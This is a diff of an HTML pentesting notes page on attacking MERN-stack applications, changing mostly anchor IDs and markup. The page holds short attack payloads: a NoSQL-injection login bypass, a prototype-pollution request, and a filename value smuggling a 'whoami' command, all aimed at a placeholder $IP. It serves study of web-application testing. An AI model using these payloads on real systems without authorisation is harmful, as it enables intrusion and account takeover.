@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:49 -->
+<!-- 2026-12-01 Tue 21:33 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Mern Stack</title>
@@ -868,21 +868,21 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org782a8a1">Components</a></li>
-<li><a href="#orgd471e91">Architecture</a></li>
-<li><a href="#org84ea106">Attack Surface</a>
+<li><a href="#org55f9374">Components</a></li>
+<li><a href="#org0b3cbed">Architecture</a></li>
+<li><a href="#org32c9980">Attack Surface</a>
 <ul>
-<li><a href="#org772f288">MongoDB — NoSQL Injection</a></li>
-<li><a href="#org6c5f2a2">Express.js — Middleware Misconfigurations</a></li>
-<li><a href="#org228c9db">Node.js — Prototype Pollution</a></li>
-<li><a href="#org4cd6fba">Node.js — Command Injection</a></li>
-<li><a href="#orgc5a2ae5">React — XSS</a></li>
-<li><a href="#orgab7d164">JWT Authentication</a></li>
-<li><a href="#org24f5eff">Dependency Vulnerabilities</a></li>
+<li><a href="#org5a435ee">MongoDB — NoSQL Injection</a></li>
+<li><a href="#orgbc5835d">Express.js — Middleware Misconfigurations</a></li>
+<li><a href="#org3c8b8a3">Node.js — Prototype Pollution</a></li>
+<li><a href="#org42d4cbe">Node.js — Command Injection</a></li>
+<li><a href="#orgf1f810a">React — XSS</a></li>
+<li><a href="#org0bc0e3a">JWT Authentication</a></li>
+<li><a href="#org2d5b37e">Dependency Vulnerabilities</a></li>
 </ul>
 </li>
-<li><a href="#org8dd93ba">Enumeration Tips</a></li>
-<li><a href="#org992d84e">Tips</a></li>
+<li><a href="#orgfdc1987">Enumeration Tips</a></li>
+<li><a href="#org44be705">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -898,9 +898,9 @@ Related: <a href="20260206T060739--web-security__concept_cybersecurity.html">Web
          <a href="20260611T065009--api-testing-methodology__cybersecurity_pentesting_technique.html">API Testing Methodology</a>
          <a href="20260611T065328--nosql-injection__cybersecurity_pentesting_technique.html">NoSQL Injection</a>
 </p>
-<div id="outline-container-org782a8a1" class="outline-2">
-<h2 id="org782a8a1">Components</h2>
-<div class="outline-text-2" id="text-org782a8a1">
+<div id="outline-container-org55f9374" class="outline-2">
+<h2 id="org55f9374">Components</h2>
+<div class="outline-text-2" id="text-org55f9374">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -946,14 +946,14 @@ Related: <a href="20260206T060739--web-security__concept_cybersecurity.html">Web
 </table>
 </div>
 </div>
-<div id="outline-container-orgd471e91" class="outline-2">
-<h2 id="orgd471e91">Architecture</h2>
-<div class="outline-text-2" id="text-orgd471e91">
+<div id="outline-container-org0b3cbed" class="outline-2">
+<h2 id="org0b3cbed">Architecture</h2>
+<div class="outline-text-2" id="text-org0b3cbed">
 <p>
 A typical MERN application flows like this:
 </p>
 
-<pre class="example" id="orgd6b5330">
+<pre class="example" id="org3d5f938">
 Browser (React) → Express.js API → Node.js → MongoDB
 </pre>
 
@@ -969,32 +969,32 @@ common as a replacement for Express routing.
 </p>
 </div>
 </div>
-<div id="outline-container-org84ea106" class="outline-2">
-<h2 id="org84ea106">Attack Surface</h2>
-<div class="outline-text-2" id="text-org84ea106">
+<div id="outline-container-org32c9980" class="outline-2">
+<h2 id="org32c9980">Attack Surface</h2>
+<div class="outline-text-2" id="text-org32c9980">
 </div>
-<div id="outline-container-org772f288" class="outline-3">
-<h3 id="org772f288">MongoDB — NoSQL Injection</h3>
-<div class="outline-text-3" id="text-org772f288">
+<div id="outline-container-org5a435ee" class="outline-3">
+<h3 id="org5a435ee">MongoDB — NoSQL Injection</h3>
+<div class="outline-text-3" id="text-org5a435ee">
 <p>
 MongoDB queries use JSON operators that can be injected if user
 input is passed directly into queries without sanitisation.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_6498d2ffd8f14208b4e1f59de72724a9>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1d8bd7faf7714971abae07f7fb0a8b5c>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_6498d2ffd8f14208b4e1f59de72724a9=document.querySelector('button[name=btn_6498d2ffd8f14208b4e1f59de72724a9]');
-copyBtnbtn_6498d2ffd8f14208b4e1f59de72724a9.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Authentication bypass\ncurl -X POST http://$IP/api/login \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"username\":\"admin\",\"password\":{\"$ne\":\"\"}}'\n`);copyBtnbtn_6498d2ffd8f14208b4e1f59de72724a9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6498d2ffd8f14208b4e1f59de72724a9.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_1d8bd7faf7714971abae07f7fb0a8b5c=document.querySelector('button[name=btn_1d8bd7faf7714971abae07f7fb0a8b5c]');
+copyBtnbtn_1d8bd7faf7714971abae07f7fb0a8b5c.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Authentication bypass\ncurl -X POST http://$IP/api/login \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"username\":\"admin\",\"password\":{\"$ne\":\"\"}}'\n`);copyBtnbtn_1d8bd7faf7714971abae07f7fb0a8b5c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1d8bd7faf7714971abae07f7fb0a8b5c.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Authentication bypass
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Authentication bypass
 </span>curl -X POST http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/api/login <span style="color: #2fafff;">\</span>
   -H <span style="color: var(--clr-string); background-color: var(--bg-string);">"Content-Type: application/json"</span> <span style="color: #2fafff;">\</span>
   -d <span style="color: var(--clr-string); background-color: var(--bg-string);">'{"username":"admin","password":{"$ne":""}}'</span>
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1002,9 +1002,9 @@ See <a href="20260611T065328--nosql-injection__cybersecurity_pentesting_techniqu
 </p>
 </div>
 </div>
-<div id="outline-container-org6c5f2a2" class="outline-3">
-<h3 id="org6c5f2a2">Express.js — Middleware Misconfigurations</h3>
-<div class="outline-text-3" id="text-org6c5f2a2">
+<div id="outline-container-orgbc5835d" class="outline-3">
+<h3 id="orgbc5835d">Express.js — Middleware Misconfigurations</h3>
+<div class="outline-text-3" id="text-orgbc5835d">
 <p>
 Express relies heavily on middleware for authentication, parsing,
 and routing. Common issues:
@@ -1023,9 +1023,9 @@ arbitrary origins are reflected</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org228c9db" class="outline-3">
-<h3 id="org228c9db">Node.js — Prototype Pollution</h3>
-<div class="outline-text-3" id="text-org228c9db">
+<div id="outline-container-org3c8b8a3" class="outline-3">
+<h3 id="org3c8b8a3">Node.js — Prototype Pollution</h3>
+<div class="outline-text-3" id="text-org3c8b8a3">
 <p>
 JavaScript's prototype chain can be polluted by injecting
 properties into <code>Object.prototype</code>, potentially affecting
@@ -1033,18 +1033,18 @@ application logic.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0b474c3d4d00463bba341ed3a7c67619>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e7e34a4676984276a4cf994ed88576cb>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_0b474c3d4d00463bba341ed3a7c67619=document.querySelector('button[name=btn_0b474c3d4d00463bba341ed3a7c67619]');
-copyBtnbtn_0b474c3d4d00463bba341ed3a7c67619.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl -X POST http://$IP/api/data \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"__proto__\":{\"admin\":true}}'\n`);copyBtnbtn_0b474c3d4d00463bba341ed3a7c67619.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0b474c3d4d00463bba341ed3a7c67619.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_e7e34a4676984276a4cf994ed88576cb=document.querySelector('button[name=btn_e7e34a4676984276a4cf994ed88576cb]');
+copyBtnbtn_e7e34a4676984276a4cf994ed88576cb.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl -X POST http://$IP/api/data \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"__proto__\":{\"admin\":true}}'\n`);copyBtnbtn_e7e34a4676984276a4cf994ed88576cb.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e7e34a4676984276a4cf994ed88576cb.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">curl -X POST http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/api/data <span style="color: #2fafff;">\</span>
+<pre class="src src-shell"><code>curl -X POST http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/api/data <span style="color: #2fafff;">\</span>
   -H <span style="color: var(--clr-string); background-color: var(--bg-string);">"Content-Type: application/json"</span> <span style="color: #2fafff;">\</span>
   -d <span style="color: var(--clr-string); background-color: var(--bg-string);">'{"__proto__":{"admin":true}}'</span>
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1053,27 +1053,27 @@ behaviour, or in some cases lead to RCE via gadget chains.
 </p>
 </div>
 </div>
-<div id="outline-container-org4cd6fba" class="outline-3">
-<h3 id="org4cd6fba">Node.js — Command Injection</h3>
-<div class="outline-text-3" id="text-org4cd6fba">
+<div id="outline-container-org42d4cbe" class="outline-3">
+<h3 id="org42d4cbe">Node.js — Command Injection</h3>
+<div class="outline-text-3" id="text-org42d4cbe">
 <p>
 If user input is passed to Node.js functions like <code>exec</code>,
 <code>execSync</code>, or <code>spawn</code>, command injection is possible.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_14bdca56f6b244cab0b4b7b7a0656c28>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_634a662743d54395a75f7348091fbbb6>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_14bdca56f6b244cab0b4b7b7a0656c28=document.querySelector('button[name=btn_14bdca56f6b244cab0b4b7b7a0656c28]');
-copyBtnbtn_14bdca56f6b244cab0b4b7b7a0656c28.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl -X POST http://$IP/api/convert \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"filename\":\"test.pdf; whoami\"}'\n`);copyBtnbtn_14bdca56f6b244cab0b4b7b7a0656c28.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_14bdca56f6b244cab0b4b7b7a0656c28.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_634a662743d54395a75f7348091fbbb6=document.querySelector('button[name=btn_634a662743d54395a75f7348091fbbb6]');
+copyBtnbtn_634a662743d54395a75f7348091fbbb6.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl -X POST http://$IP/api/convert \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"filename\":\"test.pdf; whoami\"}'\n`);copyBtnbtn_634a662743d54395a75f7348091fbbb6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_634a662743d54395a75f7348091fbbb6.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">curl -X POST http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/api/convert <span style="color: #2fafff;">\</span>
+<pre class="src src-shell"><code>curl -X POST http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/api/convert <span style="color: #2fafff;">\</span>
   -H <span style="color: var(--clr-string); background-color: var(--bg-string);">"Content-Type: application/json"</span> <span style="color: #2fafff;">\</span>
   -d <span style="color: var(--clr-string); background-color: var(--bg-string);">'{"filename":"test.pdf; whoami"}'</span>
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1082,15 +1082,15 @@ likely shells out to system tools.
 </p>
 </div>
 </div>
-<div id="outline-container-orgc5a2ae5" class="outline-3">
-<h3 id="orgc5a2ae5">React — XSS</h3>
-<div class="outline-text-3" id="text-orgc5a2ae5">
+<div id="outline-container-orgf1f810a" class="outline-3">
+<h3 id="orgf1f810a">React — XSS</h3>
+<div class="outline-text-3" id="text-orgf1f810a">
 <p>
 React escapes output by default but <code>dangerouslySetInnerHTML</code> bypasses
 this entirely. Look for it in the source:
 </p>
 
-<pre class="example" id="orge8886d9">
+<pre class="example" id="org21a0fb4">
 dangerouslySetInnerHTML={{ __html: userInput }}
 </pre>
 
@@ -1104,9 +1104,9 @@ See <a href="20260207T065314--cross-site-scripting__cybersecurity_technique.html
 </p>
 </div>
 </div>
-<div id="outline-container-orgab7d164" class="outline-3">
-<h3 id="orgab7d164">JWT Authentication</h3>
-<div class="outline-text-3" id="text-orgab7d164">
+<div id="outline-container-org0bc0e3a" class="outline-3">
+<h3 id="org0bc0e3a">JWT Authentication</h3>
+<div class="outline-text-3" id="text-org0bc0e3a">
 <p>
 MERN applications almost universally use JWT for authentication.
 Tokens are often stored in localStorage — accessible via XSS —
@@ -1127,29 +1127,29 @@ See <a href="20260611T065134--jwt-attacks__cybersecurity_pentesting_technique.ht
 </p>
 </div>
 </div>
-<div id="outline-container-org24f5eff" class="outline-3">
-<h3 id="org24f5eff">Dependency Vulnerabilities</h3>
-<div class="outline-text-3" id="text-org24f5eff">
+<div id="outline-container-org2d5b37e" class="outline-3">
+<h3 id="org2d5b37e">Dependency Vulnerabilities</h3>
+<div class="outline-text-3" id="text-org2d5b37e">
 <p>
 MERN applications pull in large numbers of npm packages. Check
 for known vulnerabilities in declared dependencies:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_5a17b9debe034bf883e87278c9ec1f84>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0dccc643c63e4b22b0cd559db64fa1b2>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_5a17b9debe034bf883e87278c9ec1f84=document.querySelector('button[name=btn_5a17b9debe034bf883e87278c9ec1f84]');
-copyBtnbtn_5a17b9debe034bf883e87278c9ec1f84.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# If you have access to the source\nnpm audit\n\n# Check package.json for version hints\ncurl http://$IP/package.json\n`);copyBtnbtn_5a17b9debe034bf883e87278c9ec1f84.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5a17b9debe034bf883e87278c9ec1f84.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_0dccc643c63e4b22b0cd559db64fa1b2=document.querySelector('button[name=btn_0dccc643c63e4b22b0cd559db64fa1b2]');
+copyBtnbtn_0dccc643c63e4b22b0cd559db64fa1b2.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# If you have access to the source\nnpm audit\n\n# Check package.json for version hints\ncurl http://$IP/package.json\n`);copyBtnbtn_0dccc643c63e4b22b0cd559db64fa1b2.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0dccc643c63e4b22b0cd559db64fa1b2.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If you have access to the source
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If you have access to the source
 </span>npm audit
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Check package.json for version hints
 </span>curl http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/package.json
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1160,9 +1160,9 @@ databases.
 </div>
 </div>
 </div>
-<div id="outline-container-org8dd93ba" class="outline-2">
-<h2 id="org8dd93ba">Enumeration Tips</h2>
-<div class="outline-text-2" id="text-org8dd93ba">
+<div id="outline-container-orgfdc1987" class="outline-2">
+<h2 id="orgfdc1987">Enumeration Tips</h2>
+<div class="outline-text-2" id="text-orgfdc1987">
 <ul class="org-ul">
 <li>Check for exposed <code>package.json</code> — reveals framework versions
 and dependencies</li>
@@ -1177,9 +1177,9 @@ deliberately by sending malformed input</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org992d84e" class="outline-2">
-<h2 id="org992d84e">Tips</h2>
-<div class="outline-text-2" id="text-org992d84e">
+<div id="outline-container-org44be705" class="outline-2">
+<h2 id="org44be705">Tips</h2>
+<div class="outline-text-2" id="text-org44be705">
 <ul class="org-ul">
 <li>MERN APIs are almost always JSON — switch <code>Content-Type</code> to
 <code>application/json</code> if a request isn't working</li>
